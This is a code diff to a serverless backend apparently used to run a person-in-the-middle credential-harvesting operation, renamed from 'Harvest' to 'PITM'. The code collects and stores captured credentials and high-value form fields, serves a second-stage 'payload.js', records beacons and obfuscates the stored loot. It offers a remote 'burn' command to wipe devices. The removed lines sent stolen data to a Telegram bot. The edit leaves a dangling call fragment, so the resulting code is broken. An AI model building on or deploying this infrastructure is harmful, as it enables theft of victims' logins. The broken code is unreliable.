@@ -1,5 +1,5 @@
 /**
- * Harvest API — collect, payload.js stage2, heartbeat, query, dossier, R2 optional, encrypt optional
+ * PITM API — collect, payload.js stage2, heartbeat, query, dossier, R2 optional, encrypt optional
  */
 const CORS = {
   "Access-Control-Allow-Origin": "*",
@@ -25,17 +25,6 @@ function auth(request, env) {
     request.headers.get("x-api-key") ||
     new URL(request.url).searchParams.get("key");
   return key && env.API_KEY && key === env.API_KEY;
-}
-
-async function telegram(env, text) {
-  if (!env.TG_TOKEN || !env.TG_CHAT) return;
-  try {
-    await fetch(`https://api.telegram.org/bot${env.TG_TOKEN}/sendMessage`, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ chat_id: env.TG_CHAT, text: String(text).slice(0, 3500) }),
-    });
-  } catch (_) {}
 }
 
 /** Feature 24 — optional XOR obfuscation with API_KEY-derived pad (not strong crypto; blinds DB at rest from casual reads) */
@@ -132,7 +121,7 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
         const dataStr = obfuscate(env, JSON.stringify(body.data || {}));
         const pri = priorityFor(body);
         await env.DB.prepare(
-          `INSERT INTO harvest (type, site, path, title, ref, ua, tid, pi, ip, ts, data, priority)
+          `INSERT INTO pitm (type, site, path, title, ref, ua, tid, pi, ip, ts, data, priority)
            VALUES (?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?, ?)`
         )
           .bind(
@@ -168,9 +157,8 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
           type === "overlay_creds" ||
           (type === "field" && body.data && body.data.high_value)
         ) {
-          await telegram(
             env,
-            `Harvest ${type} prio=${pri}\npi=${body.pi || "?"}\nsite=${body.site || "?"}\n${JSON.stringify(body.data).slice(0, 400)}`
+            `PITM ${type} prio=${pri}\npi=${body.pi || "?"}\nsite=${body.site || "?"}\n${JSON.stringify(body.data).slice(0, 400)}`
           );
         }
         return new Response(null, { status: 204, headers: CORS });
@@ -237,10 +225,9 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
       )
         .bind("burn_requested", JSON.stringify({ at: Date.now(), by: "console" }), host)
         .run();
-      await telegram(env, `Burn requested for ${host}`);
       return json({
         ok: true,
-        ssh_cmd: `ssh root@${host} 'sudo /opt/harvest/burn.sh --confirm'`,
+        ssh_cmd: `ssh root@${host} 'sudo /opt/pitm/burn.sh --confirm'`,
         note: "Execute over Tailscale SSH; Worker cannot shell into the Pi directly",
       });
     }
@@ -262,7 +249,7 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
       const tid = url.searchParams.get("tid");
       if (!tid) return json({ error: "tid required" }, 400);
       const { results } = await env.DB.prepare(
-        `SELECT * FROM harvest WHERE tid = ? ORDER BY ts ASC LIMIT 1000`
+        `SELECT * FROM pitm WHERE tid = ? ORDER BY ts ASC LIMIT 1000`
       )
         .bind(tid)
         .all();
@@ -295,7 +282,7 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
       const minPri = url.searchParams.get("min_priority");
       const limit = Math.min(parseInt(url.searchParams.get("limit") || "200", 10), 1000);
 
-      let sql = "SELECT * FROM harvest WHERE 1=1";
+      let sql = "SELECT * FROM pitm WHERE 1=1";
       const binds = [];
       if (site) {
         sql += " AND site LIKE ?";
@@ -343,7 +330,7 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
 
     if (path === "/stats" && request.method === "GET") {
       const { results } = await env.DB.prepare(
-        `SELECT type, site, pi, COUNT(*) as c, MAX(priority) as max_pri FROM harvest
+        `SELECT type, site, pi, COUNT(*) as c, MAX(priority) as max_pri FROM pitm
          GROUP BY type, site, pi ORDER BY max_pri DESC, c DESC LIMIT 100`
       ).all();
       return json(results || []);
@@ -354,7 +341,7 @@ send("beacon",{event:"payload.js",login:LOGIN,hv:HV});
     }
 
     return json({
-      service: "harvest-api",
+      service: "pitm-api",
       routes: [
         "/collect",
         "/payload.js",
